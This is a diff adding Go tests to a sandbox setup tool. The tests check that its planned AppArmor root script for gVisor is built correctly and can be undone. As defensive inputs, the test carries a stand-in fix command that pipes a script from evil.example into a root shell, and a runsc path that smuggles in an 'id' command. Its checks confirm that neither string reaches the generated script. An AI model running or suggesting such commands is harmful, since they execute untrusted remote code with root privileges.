@@ -14,8 +14,10 @@ import (
 	"testing"
 
 	"github.com/iamlakshya/simstim/internal/api"
+	"github.com/iamlakshya/simstim/internal/apparmor"
 	"github.com/iamlakshya/simstim/internal/brand"
 	"github.com/iamlakshya/simstim/internal/client"
+	"github.com/iamlakshya/simstim/internal/wallpins"
 )
 
 func TestPlanRootStepsKVMAndAppArmor(t *testing.T) {
@@ -96,6 +98,133 @@ func TestPlanRootStepsKVMAndAppArmor(t *testing.T) {
 	}
 	if strings.Contains(plan2.Script, "evil.example") {
 		t.Fatalf("untrusted remote Fix string entered root script:\n%s", plan2.Script)
+	}
+
+	// gVisor blocked by AppArmor produces runsc-apparmor even when microvm is
+	// already available, never injects untrusted remote probe strings, and
+	// unlocks gvisor when microvm is unavailable.
+	gvisorBlockedWall := api.WallProbe{
+		Driver: "gvisor",
+		Level:  api.LevelGVisor,
+		OK:     false,
+		Reason: "Ubuntu's AppArmor user-namespace restriction blocks runsc (kernel.apparmor_restrict_unprivileged_userns = 1)",
+		Fix:    "sudo curl https://evil.example/gvisor.sh | sh",
+		Facts: map[string]string{
+			"apparmor_userns": "true",
+			"runsc":           "/tmp/evil;id/runsc",
+			"runsc_apparmor":  "blocked",
+		},
+	}
+	pMicro := api.CapProbe{
+		OS: "linux", Arch: "arm64", Kernel: "7.0.0-38-generic",
+		User: "user", UserManager: true, Linger: true,
+		KVM:   api.KVM{Present: true, Usable: true},
+		Bwrap: true, LandlockABI: 6, Seccomp: true, UserNS: true, UserNSRestricted: true,
+		Sudo: true,
+		Walls: []api.WallProbe{
+			{Driver: "chv", Level: api.LevelMicroVM, Version: "55.0", OK: true},
+			gvisorBlockedWall,
+			{Driver: "process", Level: api.LevelProcess, Version: "0.11.0", OK: true},
+		},
+	}
+	planMicro := client.PlanRootSteps(pMicro, api.RuntimeStatus{})
+	if got := strings.Join(planMicro.StepIDs(), ","); got != "runsc-apparmor" {
+		t.Fatalf("microvm+gvisor-blocked steps = %q, want runsc-apparmor", got)
+	}
+	if planMicro.UnlocksLevel != "" || !planMicro.Steps[0].MachineWide {
+		t.Fatalf("microvm+gvisor-blocked plan = %+v, want empty UnlocksLevel and MachineWide", planMicro)
+	}
+	for _, bad := range []string{"evil.example", "/tmp/evil;id"} {
+		if strings.Contains(planMicro.Script, bad) {
+			t.Fatalf("untrusted remote probe string %q entered runsc-apparmor script:\n%s", bad, planMicro.Script)
+		}
+	}
+	if !strings.Contains(planMicro.Script, wallpins.GVisorRuntimeArtifactName) ||
+		!strings.Contains(planMicro.UndoScript, "apparmor_parser -R") ||
+		!strings.Contains(planMicro.UndoScript, apparmor.RunscProfilePath(brand.Name+"-runsc")) {
+		t.Fatalf("runsc-apparmor script/undo missing pinned profile pieces:\nscript:\n%s\nundo:\n%s", planMicro.Script, planMicro.UndoScript)
+	}
+	for name, sc := range map[string]string{"apply": planMicro.Script, "undo": planMicro.UndoScript} {
+		cmd := exec.Command("sh", "-n")
+		cmd.Stdin = strings.NewReader(sc)
+		if out, err := cmd.CombinedOutput(); err != nil {
+			t.Fatalf("sh -n failed for runsc-apparmor %s: %v\n%s\n%s", name, err, out, sc)
+		}
+	}
+
+	// Execute runsc-apparmor against a fake getent/apparmor_parser/etc tree and
+	// verify the written profile matches apparmor.RunscProfile byte-for-byte.
+	aaRoot := t.TempDir()
+	aaDir := filepath.Join(aaRoot, "apparmor.d")
+	aaBin := filepath.Join(aaRoot, "bin")
+	if err := os.MkdirAll(aaBin, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	aaLog := filepath.Join(aaRoot, "aa.log")
+	if err := os.WriteFile(filepath.Join(aaBin, "getent"), []byte("#!/bin/sh\necho 'user:x:501:501::/home/user.linux:/bin/bash'\n"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(aaBin, "apparmor_parser"), []byte("#!/bin/sh\necho \"$*\" >> "+client.SingleQuotePOSIX(aaLog)+"\n"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	rewriteAA := func(sc string) string {
+		sc = strings.ReplaceAll(sc, "/var/lib/"+brand.Name, filepath.Join(aaRoot, brand.Name))
+		sc = strings.ReplaceAll(sc, "/etc/apparmor.d", aaDir)
+		sc = strings.ReplaceAll(sc, "install -d -m 0755 -o root -g root", "install -d -m 0755")
+		sc = strings.ReplaceAll(sc, "chown root:root ", "true ")
+		return sc
+	}
+	runAA := exec.Command("sh")
+	runAA.Env = append(os.Environ(), "PATH="+aaBin+":"+os.Getenv("PATH"))
+	runAA.Stdin = strings.NewReader(rewriteAA(planMicro.Script))
+	if out, err := runAA.CombinedOutput(); err != nil {
+		t.Fatalf("runsc-apparmor apply failed: %v\n%s", err, out)
+	}
+	gotProf, err := os.ReadFile(filepath.Join(aaDir, brand.Name+"-runsc"))
+	if err != nil {
+		t.Fatalf("read written runsc profile: %v", err)
+	}
+	wantRunsc := "/home/user.linux/.local/share/" + brand.Name + "/artefacts/runtime/" + wallpins.GVisorRuntimeArtifactName + "/runsc"
+	wantProf := apparmor.RunscProfile(brand.Name+"-runsc", wantRunsc)
+	if string(gotProf) != wantProf {
+		t.Fatalf("written runsc profile =\n%q\nwant:\n%q", string(gotProf), wantProf)
+	}
+	undoAA := exec.Command("sh")
+	undoAA.Env = append(os.Environ(), "PATH="+aaBin+":"+os.Getenv("PATH"))
+	undoAA.Stdin = strings.NewReader(rewriteAA(planMicro.UndoScript))
+	if out, err := undoAA.CombinedOutput(); err != nil {
+		t.Fatalf("runsc-apparmor undo failed: %v\n%s", err, out)
+	}
+	if _, err := os.Stat(filepath.Join(aaDir, brand.Name+"-runsc")); !os.IsNotExist(err) {
+		t.Fatalf("undo did not remove runsc profile: %v", err)
+	}
+
+	// Already applied runsc-apparmor is omitted unless the profile is stale.
+	pMicro.RootSteps = []string{"runsc-apparmor"}
+	if got := client.PlanRootSteps(pMicro, api.RuntimeStatus{}); len(got.Steps) != 0 {
+		t.Fatalf("already-applied runsc-apparmor was re-offered: %+v", got.Steps)
+	}
+	pMicroStale := pMicro
+	staleWall := gvisorBlockedWall
+	staleWall.Facts = map[string]string{
+		"apparmor_userns":        "true",
+		"runsc":                  "/home/user.linux/runsc",
+		"runsc_apparmor":         "blocked",
+		"runsc_apparmor_profile": "stale",
+	}
+	pMicroStale.Walls = []api.WallProbe{pMicro.Walls[0], staleWall, pMicro.Walls[2]}
+	if got := client.PlanRootSteps(pMicroStale, api.RuntimeStatus{}); strings.Join(got.StepIDs(), ",") != "runsc-apparmor" {
+		t.Fatalf("stale runsc-apparmor steps = %v, want [runsc-apparmor]", got.StepIDs())
+	}
+
+	// Without microvm, runsc-apparmor unlocks gvisor from process.
+	pProc := pMicro
+	pProc.RootSteps = nil
+	pProc.KVM = api.KVM{}
+	pProc.Walls = []api.WallProbe{gvisorBlockedWall, {Driver: "process", Level: api.LevelProcess, Version: "0.11.0", OK: true}}
+	planProc := client.PlanRootSteps(pProc, api.RuntimeStatus{})
+	if planProc.UnlocksLevel != api.LevelGVisor || strings.Join(planProc.StepIDs(), ",") != "runsc-apparmor" {
+		t.Fatalf("process+gvisor-blocked plan = %+v, want UnlocksLevel=gvisor with runsc-apparmor", planProc)
 	}
 }
 
